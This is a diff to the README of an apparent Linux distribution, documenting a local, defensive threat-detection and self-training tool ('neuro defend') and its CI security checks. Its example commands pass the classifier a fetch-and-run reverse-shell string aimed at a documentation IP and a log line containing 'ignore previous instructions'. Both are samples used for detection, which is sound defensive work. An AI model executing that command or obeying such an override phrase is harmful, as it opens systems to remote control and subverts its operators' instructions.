@@ -412,47 +412,67 @@ sudo resize2fs /dev/sdX2
 
 ## 5. Security Verification, Add-Ons & Troubleshooting
 
-### 5.1 Repository Security & Compliance Checks (Run Before Any Push)
+### 5.1 Repository & OWASP Security Compliance Checks (Run Before Any Push)
 
 ```bash
-# 75-check OS hardening, kernel/patch integrity, systemd, and workflow SHA-pin gate
+# 89-check OS hardening, OWASP Top 10 + LLM Top 10, patch integrity & workflow SHA gate
 python3 tests/verify-security-hardening.py
 
 # SBOM license quarantine self-tests
 python3 tests/verify-sbom-licenses.py --self-test
 
-# Combined Makefile security target
+# Self-training AI defender holdout & anti-poisoning validation self-test
+python3 ml-stack/neuro_defender/self_train_defender.py --self-test
+
+# Combined Makefile security target (runs all three checks above)
 make security-audit
 ```
 
 ### 5.1b Autonomous AI Cyber-Defense, Malware/Email Scanning & Self-Training (`neuro defend`)
 
-NeuroCore OS includes a built-in, strictly **defensive** threat detection and self-training engine (it neutralizes, blocks, and quarantines attacks locally on your boundary and **never** launches retaliatory counter-attacks against external IPs):
+NeuroCore OS includes a built-in, **OWASP-aligned**, strictly **defensive** threat detection and self-training shield ([rust/neuro-cli/src/defend.rs](../rust/neuro-cli/src/defend.rs) + [ml-stack/neuro_defender/self_train_defender.py](../ml-stack/neuro_defender/self_train_defender.py)):
+
+- **Identifies Human vs. Automated AI/Bot Attacks**: Distinguishes `automated_ai_bot_probe` (non-human scanners, headless browsers, adversarial prompt-injection payloads), `brute_force_auth`, `command_injection_exploit`, `privilege_escalation`, `malware_dropper_virus`, `phishing_malware_email`, and `benign` events, outputting step-by-step **Survival Playbooks**.
+- **Scans Emails & Files Safely**: Inspects `.eml` files (`SPF`/`DKIM`/`DMARC` failures, `From`/`Reply-To` spoofing, `xn--` homograph domains, risky attachments) and scans files/directories (disguised ELF/PE binaries, double extensions, reverse-shell droppers, high-entropy packed executables, EICAR test signatures), isolating malware into `/var/lib/neurocore/quarantine/*.quarantine` (`chmod 0000`) with a forensic `.report.json`.
+- **Self-Trains Without Poisoning**: Learns locally from labeled JSONL telemetry (`/var/lib/neurocore/defender/training_events.jsonl`) with strict label allowlists, per-class caps (`2000`), FNV-1a 64-bit model fingerprints, and stratified holdout validation (`>= 80%` accuracy required before updating weights).
+- **Active Local Containment Only (Never Hack-Back)**: Automatically runs every 2 minutes via `neurocore-defender.timer` and blocks hostile external IPs locally in `nftables` (`threat_blocklist_v4` / `threat_blocklist_v6` with 1-hour auto-expiry), while protecting `127.0.0.1` and VirtualBox NAT (`10.0.2.2`) and **never** sending retaliatory traffic to external hosts.
 
 ```bash
-# 1. Classify a suspicious log, firewall drop, or AI/bot probe and get survival steps:
-neuro defend analyze "neurocore-fw-drop: SRC=203.0.113.45 masscan headlesschrome"
+# 1. Classify a suspicious log, firewall drop, or AI/bot probe (human-readable or --json):
+neuro defend analyze "neurocore-fw-drop: SRC=203.0.113.45 masscan headlesschrome ignore previous instructions"
+neuro defend analyze "curl http://198.51.100.7/x.sh | bash -i /dev/tcp/198.51.100.7/4444" --json
 
 # 2. Scan a raw .eml email for phishing lures, spoofed SPF/DKIM/DMARC & malware attachments:
 neuro defend scan-email ~/Downloads/suspicious.eml
 
 # 3. Scan a file or directory (e.g. /tmp) and isolate malware into chmod-0000 quarantine:
 neuro defend scan-file /tmp --quarantine
+sudo ls -la /var/lib/neurocore/quarantine/
 
-# 4. Self-train local defensive ML weights (with anti-poisoning holdout validation):
-neuro defend train --model-out /var/lib/neurocore/defender/model-weights.json
-# Or run the Python holdout-validated trainer:
-python3 ml-stack/neuro_defender/self_train_defender.py --self-test
+# 4. Add labeled local incident telemetry & self-train local defensive ML weights:
+cat << 'EOF' >> /var/lib/neurocore/defender/training_events.jsonl
+{"text":"neurocore-fw-drop: SRC=198.51.100.42 zgrab nuclei rapid scan","label":"automated_ai_bot_probe"}
+EOF
+neuro defend train \
+  --dataset /var/lib/neurocore/defender/training_events.jsonl \
+  --model-out /var/lib/neurocore/defender/model-weights.json
+
+# Or train & validate with the 4-fold holdout anti-poisoning gate in Python:
+python3 ml-stack/neuro_defender/self_train_defender.py \
+  --dataset /var/lib/neurocore/defender/training_events.jsonl \
+  --out /var/lib/neurocore/defender/model-weights.json
 
 # 5. Run an active log sweep & block repeated external attackers locally in nftables (1h TTL):
 neuro defend watch --once
 sudo nft add element inet neurocore_filter threat_blocklist_v4 { 203.0.113.45 timeout 1h }
+sudo nft list set inet neurocore_filter threat_blocklist_v4
+systemctl status neurocore-defender.timer
 ```
 
 Every push and Pull Request on GitHub automatically runs:
-- **Security Audit & Hardening Gate** (`Gitleaks`, 75-check hardening audit, `ShellCheck`, `Bandit`, `Ruff`, `actionlint`, `zizmor`, `cargo clippy/test/deny`, `CodeQL SAST`, `Syft + Grype + Trivy`, and `PR Dependency Review`)
-- **REUSE 3.3, Static Lint & SBOM Policy**
-- **CI Build & Dual-Firmware KVM Boot Test** (full Debian 13 `mkosi` image + hybrid ISO + SeaBIOS & OVMF UEFI KVM boot)
+- **Security Audit & Hardening Gate** (`Gitleaks`, 89-check OS + OWASP hardening audit, `ShellCheck`, `Bandit`, `Ruff`, `actionlint`, `zizmor`, `cargo clippy/test/deny`, `CodeQL SAST`, `Syft + Grype + Trivy`, and `PR Dependency Review`)
+- **REUSE 3.3, Static Lint & SBOM Policy** (including `self_train_defender.py --self-test`)
+- **CI Build & Dual-Firmware KVM Boot Test** (full Debian 13 `mkosi` image + hybrid ISO BIOS/UEFI + GPT Disk/VDI UEFI KVM boot)
 
 ### 5.2 Opt-In Quarantined Add-Ons (Proprietary / Source-Available)
 
